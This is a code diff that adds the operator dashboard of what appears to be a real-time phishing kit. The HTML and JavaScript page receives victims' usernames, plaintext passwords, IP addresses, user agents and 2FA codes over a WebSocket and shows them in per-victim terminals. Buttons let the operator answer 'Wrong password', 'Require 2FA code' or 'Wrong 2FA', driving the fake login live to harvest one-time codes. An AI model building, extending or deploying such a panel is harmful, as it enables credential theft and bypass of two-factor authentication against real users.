@@ -1,0 +1,427 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Admin Page - Connection Terminals</title>
+  <style>
+    :root {
+      --bg: #0a0f1c;
+      --panel: #0f172a;
+      --border: #1f2937;
+      --accent: #a855f7;
+      --text: #e5e7eb;
+      --muted: #9ca3af;
+    }
+
+    * { box-sizing: border-box; }
+
+    body {
+      margin: 0;
+      font-family: "Segoe UI", Tahoma, sans-serif;
+      background: radial-gradient(circle at 70% 20%, #1f2937, #0a0f1c 45%, #0a0f1c);
+      color: var(--text);
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 24px;
+    }
+
+    .card {
+      width: 100%;
+      max-width: 960px;
+      background: var(--panel);
+      border: 1px solid var(--border);
+      border-radius: 16px;
+      padding: 24px;
+      box-shadow: 0 24px 80px rgba(0, 0, 0, 0.35);
+    }
+
+    .header {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 12px;
+      margin-bottom: 16px;
+    }
+
+    .badge {
+      display: inline-flex;
+      align-items: center;
+      gap: 8px;
+      padding: 8px 12px;
+      background: #8b5cf6;
+      color: #0b1020;
+      font-weight: 700;
+      border-radius: 999px;
+      letter-spacing: 0.02em;
+    }
+
+    .status {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      font-weight: 600;
+      color: var(--muted);
+    }
+
+    .dot {
+      width: 10px;
+      height: 10px;
+      border-radius: 50%;
+      background: #ef4444;
+      box-shadow: 0 0 0 6px rgba(239, 68, 68, 0.15);
+      transition: background 0.2s ease, box-shadow 0.2s ease;
+    }
+
+    .dot.online {
+      background: #22c55e;
+      box-shadow: 0 0 0 6px rgba(34, 197, 94, 0.15);
+    }
+
+    p { color: var(--muted); margin: 0 0 12px; line-height: 1.6; }
+
+    .connections {
+      display: grid;
+      gap: 12px;
+      margin: 16px 0 8px;
+      grid-template-columns: 1fr;
+    }
+
+    .user-card {
+      padding: 14px;
+      border: 1px solid var(--border);
+      border-radius: 12px;
+      background: #0b1220;
+      display: grid;
+      gap: 10px;
+      min-height: 220px;
+    }
+
+    .card-head {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 12px;
+    }
+
+    .chip {
+      padding: 8px 10px;
+      background: #0b1220;
+      border: 1px solid var(--border);
+      border-radius: 10px;
+      display: inline-flex;
+      align-items: center;
+      gap: 8px;
+      font-weight: 600;
+      color: #cbd5e1;
+    }
+
+    .status-dot {
+      width: 10px;
+      height: 10px;
+      border-radius: 50%;
+      background: #ef4444;
+      box-shadow: 0 0 0 6px rgba(239, 68, 68, 0.15);
+      transition: background 0.2s ease, box-shadow 0.2s ease;
+    }
+
+    .status-dot.online {
+      background: #22c55e;
+      box-shadow: 0 0 0 6px rgba(34, 197, 94, 0.15);
+    }
+
+    .actions {
+      display: flex;
+      gap: 10px;
+      justify-content: flex-end;
+      flex-wrap: wrap;
+    }
+
+    .actions button {
+      border: none;
+      background: #1d4ed8;
+      color: #e2e8f0;
+      padding: 10px 12px;
+      border-radius: 10px;
+      font-weight: 700;
+      cursor: pointer;
+      transition: transform 0.15s ease, box-shadow 0.15s ease;
+    }
+
+    .actions button.deny {
+      background: #ef4444;
+      color: #0b1020;
+    }
+
+    .actions button:disabled {
+      opacity: 0.5;
+      cursor: not-allowed;
+    }
+
+    .actions button:hover:not(:disabled) {
+      transform: translateY(-1px);
+      box-shadow: 0 10px 26px rgba(168, 85, 247, 0.25);
+    }
+
+    .terminal {
+      background: #050915;
+      border: 1px solid var(--border);
+      border-radius: 10px;
+      padding: 10px;
+      min-height: 140px;
+      font-family: "SFMono-Regular", Consolas, "Liberation Mono", Menlo, monospace;
+      font-size: 12px;
+      color: #cbd5e1;
+      white-space: pre-wrap;
+      max-height: 260px;
+      overflow-y: auto;
+    }
+
+    .meta {
+      font-size: 12px;
+      color: var(--muted);
+      line-height: 1.4;
+    }
+
+    .log {
+      margin-top: 12px;
+      padding: 12px;
+      background: #0b1220;
+      border: 1px solid var(--border);
+      border-radius: 12px;
+      min-height: 72px;
+      font-family: "SFMono-Regular", Consolas, "Liberation Mono", Menlo, monospace;
+      font-size: 13px;
+      color: #cbd5e1;
+    }
+  </style>
+</head>
+<body>
+  <div class="card">
+    <div class="header">
+      <span class="badge">Admin page</span>
+      <span class="status">
+        <span class="dot" id="status-dot"></span>
+        <span id="status-text">Disconnected</span>
+      </span>
+    </div>
+    <p>Each active user connection has its own terminal. Login submissions appear inside the matching user card so you can respond without losing the view.</p>
+
+    <div class="connections" id="connections"></div>
+
+    <div class="log" id="log">Waiting for server...</div>
+  </div>
+
+  <script>
+    const statusDot = document.getElementById('status-dot');
+    const statusText = document.getElementById('status-text');
+    const logEl = document.getElementById('log');
+    const connectionsEl = document.getElementById('connections');
+
+    let socket;
+    const userCards = new Map(); // userId -> elements/meta
+
+    const params = new URLSearchParams(location.search);
+    const sessionId = params.get('id');
+
+    function setStatus(text, online) {
+      statusText.textContent = text;
+      statusDot.classList.toggle('online', online);
+    }
+
+    function log(message) {
+      const now = new Date().toLocaleTimeString();
+      logEl.textContent = `[${now}] ${message}`;
+    }
+
+    function connect() {
+      if (!sessionId) {
+        log('Missing ?id= in URL. Add one to pair with users.');
+        return;
+      }
+      socket = new WebSocket(`ws://${location.host}/ws?role=admin&id=${encodeURIComponent(sessionId)}`);
+
+      socket.addEventListener('open', () => {
+        setStatus('Connected', true);
+        log('Connected to server.');
+      });
+
+      socket.addEventListener('close', () => {
+        setStatus('Disconnected', false);
+        log('Connection closed. Reconnecting in 2s...');
+        setTimeout(connect, 2000);
+      });
+
+      socket.addEventListener('error', () => {
+        log('WebSocket error.');
+      });
+
+      socket.addEventListener('message', (event) => {
+        try {
+          const msg = JSON.parse(event.data);
+          if (msg.sessionId && msg.sessionId !== sessionId) return;
+          if (msg.type === 'login_attempt') {
+            ensureUserCard(msg.userId, true);
+            setMeta(msg.userId, msg);
+            logToUser(
+              msg.userId,
+              `Login attempt\n  username: ${msg.username || 'n/a'}\n  password: ${msg.password || 'n/a'}\n  ip: ${msg.ip || 'n/a'}\n  ua: ${msg.userAgent || 'n/a'}`,
+            );
+            enableActions(msg.userId, msg);
+            log(`Login attempt from ${msg.username || 'unknown'} (${msg.userId}).`);
+          } else if (msg.type === 'two_fa_code') {
+            ensureUserCard(msg.userId, true);
+            setMeta(msg.userId, msg);
+            enableActions(msg.userId, msg); // re-enable actions including Wrong 2FA
+            logToUser(msg.userId, `2FA code submitted: ${msg.code || ''}`);
+            log(`2FA code from ${msg.userId}.`);
+          } else if (msg.type === 'user_list') {
+            syncUserCards(msg.users || []);
+          } else if (msg.type === 'user_connected' || msg.type === 'user_disconnected') {
+            if (msg.type === 'user_connected') {
+              ensureUserCard(msg.userId, true);
+              setMeta(msg.userId, msg);
+              logToUser(msg.userId, 'Connected.');
+            } else {
+              markDisconnected(msg.userId);
+              logToUser(msg.userId, 'Disconnected.');
+            }
+            log(`User ${msg.userId} ${msg.type === 'user_connected' ? 'connected' : 'disconnected'}.`);
+          } else if (msg.type === 'ack') {
+            log(msg.message || 'Action acknowledged.');
+          } else if (msg.type === 'error') {
+            log(`Error: ${msg.message}`);
+          } else if (msg.type === 'registered' || msg.type === 'hello') {
+            log(msg.message || 'Registered as admin.');
+          }
+        } catch (err) {
+          log('Bad message from server.');
+        }
+      });
+    }
+
+    function ensureUserCard(userId, online) {
+      if (!userId) return;
+      if (userCards.has(userId)) {
+        setOnlineState(userId, online);
+        return;
+      }
+
+      const card = document.createElement('div');
+      card.className = 'user-card';
+      card.dataset.userId = userId;
+      card.innerHTML = `
+        <div class="card-head">
+          <span class="chip"><span class="status-dot${online ? ' online' : ''}"></span>${userId}</span>
+          <div class="actions">
+            <button class="deny" data-action="wrong_password" disabled>Wrong password</button>
+            <button data-action="two_fa" disabled>Require 2FA code</button>
+            <button class="deny" data-action="wrong_2fa" disabled>Wrong 2FA</button>
+          </div>
+        </div>
+        <div class="meta" data-meta></div>
+        <div class="terminal" aria-live="polite"></div>
+      `;
+
+      const terminal = card.querySelector('.terminal');
+      const statusDotEl = card.querySelector('.status-dot');
+      const actionBtns = card.querySelectorAll('button');
+      const metaEl = card.querySelector('[data-meta]');
+
+      actionBtns.forEach((btn) => {
+        btn.addEventListener('click', () => {
+          sendResponse(userId, btn.dataset.action);
+          actionBtns.forEach((b) => (b.disabled = true));
+        });
+      });
+
+      userCards.set(userId, { card, terminal, statusDot: statusDotEl, actionBtns, metaEl, meta: {} });
+      connectionsEl.prepend(card);
+    }
+
+    function logToUser(userId, message) {
+      const entry = userCards.get(userId);
+      if (!entry) return;
+      const now = new Date().toLocaleTimeString();
+      entry.terminal.textContent += `[${now}] ${message}\n`;
+      entry.terminal.scrollTop = entry.terminal.scrollHeight;
+    }
+
+    function enableActions(userId, data) {
+      const entry = userCards.get(userId);
+      if (!entry) return;
+      entry.actionBtns.forEach((btn) => (btn.disabled = false));
+      logToUser(userId, `Awaiting response -> username: ${data.username || 'n/a'} | password: ${data.password || 'n/a'}`);
+    }
+
+    function setOnlineState(userId, online) {
+      const entry = userCards.get(userId);
+      if (!entry) return;
+      entry.statusDot.classList.toggle('online', online);
+      if (!online) {
+        entry.actionBtns.forEach((btn) => (btn.disabled = true));
+      }
+    }
+
+    function markDisconnected(userId) {
+      setOnlineState(userId, false);
+    }
+
+    function setMeta(userId, data) {
+      const entry = userCards.get(userId);
+      if (!entry || !entry.metaEl) return;
+      entry.meta = {
+        ip: data.ip || entry.meta.ip || 'n/a',
+        userAgent: data.userAgent || entry.meta.userAgent || 'n/a',
+      };
+      entry.metaEl.textContent = `IP: ${entry.meta.ip} | UA: ${entry.meta.userAgent}`;
+    }
+
+    function syncUserCards(users) {
+      const incoming = new Set(users.map((u) => u.userId));
+
+      for (const [userId, value] of userCards.entries()) {
+        if (!incoming.has(userId)) {
+          value.card.remove();
+          userCards.delete(userId);
+        }
+      }
+
+      users.forEach(({ userId, ip, userAgent }) => {
+        ensureUserCard(userId, true);
+        setOnlineState(userId, true);
+        setMeta(userId, { ip, userAgent });
+      });
+
+      if (!users.length) {
+        connectionsEl.innerHTML = '';
+        const empty = document.createElement('div');
+        empty.textContent = 'No active users.';
+        empty.style.color = 'var(--muted)';
+        connectionsEl.appendChild(empty);
+      }
+    }
+
+    function sendResponse(userId, action) {
+      if (!socket || socket.readyState !== WebSocket.OPEN) {
+        log('Cannot respond: socket not connected.');
+        return;
+      }
+
+      socket.send(
+        JSON.stringify({
+          type: 'respond_login',
+          userId,
+          result: action,
+        }),
+      );
+      log(`Responded to ${userId} with ${action}.`);
+      logToUser(userId, `Responded with: ${action}`);
+    }
+
+    connect();
+  </script>
+</body>
+</html>
